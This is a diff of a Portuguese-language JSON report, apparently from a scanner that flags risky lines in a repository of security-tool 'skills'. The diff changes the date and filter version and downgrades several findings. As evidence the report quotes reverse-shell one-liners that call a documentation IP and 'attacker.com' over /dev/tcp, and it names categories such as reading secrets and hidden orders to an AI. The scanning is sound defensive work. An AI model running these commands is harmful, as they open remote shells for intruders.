@@ -1,10 +1,10 @@
 [
  {
   "commit": "ffc27f8e002a80a8986d4f942389a3f1736e22a1",
-  "data": "2026-12-28",
+  "data": "2026-12-30",
   "veredito": "VERMELHO",
   "atalaia": "fb2a9a4",
-  "filtro": 4,
+  "filtro": 5,
   "trechos": [
    [
     "Baixa da internet e executa na hora",
@@ -31,22 +31,16 @@
     "bash -c 'bash -i >& /dev/tcp/198.51.100.10/4444 0>&1'"
    ],
    [
-    "Envio de dado para fora",
-    "skills/field-journal/seed-012_log4shell-jndi-rce.md",
-    23,
-    "4. 起利用服务(自建公网 VPS 或 ngrok 反代)"
-   ],
-   [
     "Abre acesso remoto ao computador (shell reverso) (dentro de texto codificado)",
     "skills/field-journal/seed-012_log4shell-jndi-rce.md",
     80,
     "bash -i >& /dev/tcp/attacker.com/4444 0>&1"
    ],
    [
-    "Instala pacote direto de um endereço da internet",
-    "skills/ida-reverse/LOCAL-SETUP.md",
-    23,
-    "python -m pip install \"git+https://github.com/mrexodia/ida-pro-mcp.git\""
+    "Envio de dado para fora",
+    "skills/malware-analysis/references/sandbox-orchestration.md",
+    27,
+    "curl -F \"file=@sample.exe\" http://localhost:8000/apiv2/tasks/create/file/"
    ],
    [
     "Copia todas as variáveis de ambiente (leva todas as chaves)",
@@ -84,7 +78,7 @@
    [
     "alto",
     "Envio de dado para fora",
-    "skills/field-journal/seed-012_log4shell-jndi-rce.md"
+    "skills/malware-analysis/references/sandbox-orchestration.md"
    ],
    [
     "alto",
@@ -103,11 +97,6 @@
    ],
    [
     "alto",
-    "Instala pacote direto de um endereço da internet",
-    "skills/ida-reverse/LOCAL-SETUP.md"
-   ],
-   [
-    "alto",
     "Lê segredo ou arquivo pessoal",
     "skills/attack-chain/SKILL.md"
    ],
@@ -115,11 +104,6 @@
     "alto",
     "Ordem escondida para a inteligência artificial",
     "skills/llm-security/SKILL.md"
-   ],
-   [
-    "alto",
-    "Troca a fonte de onde os pacotes são baixados",
-    "skills/pentest-tools/src-hunter/references/payloader/by-category/web/供应链攻击.md"
    ],
    [
     "medio",
@@ -173,6 +157,11 @@
    ],
    [
     "medio",
+    "Envio de dado para fora (só citado: integração com serviço de mensagem ou túnel)",
+    "skills/field-journal/seed-012_log4shell-jndi-rce.md"
+   ],
+   [
+    "medio",
     "Executa comando ou código no computador",
     ".github/workflows/compat-radar.yml"
    ],
@@ -185,6 +174,11 @@
     "medio",
     "Instala algo que continua rodando depois (poder sensível)",
     "skills/pentest-tools/references/network-attack-defense.md"
+   ],
+   [
+    "medio",
+    "Instala pacote direto de um endereço da internet (só citado: instalação de fonte conhecida ou escolhida por variável)",
+    "skills/ida-reverse/LOCAL-SETUP.md"
    ],
    [
     "medio",
@@ -225,6 +219,11 @@
     "medio",
     "Programa ou binário que não dá para ler por dentro",
     "skills/pentest-tools/src-hunter/references/payloader/by-category/web/文件漏洞.md"
+   ],
+   [
+    "medio",
+    "Troca a fonte de onde os pacotes são baixados (só citado: instalação de fonte conhecida ou escolhida por variável)",
+    "skills/pentest-tools/src-hunter/references/payloader/by-category/web/供应链攻击.md"
    ]
   ]
  }
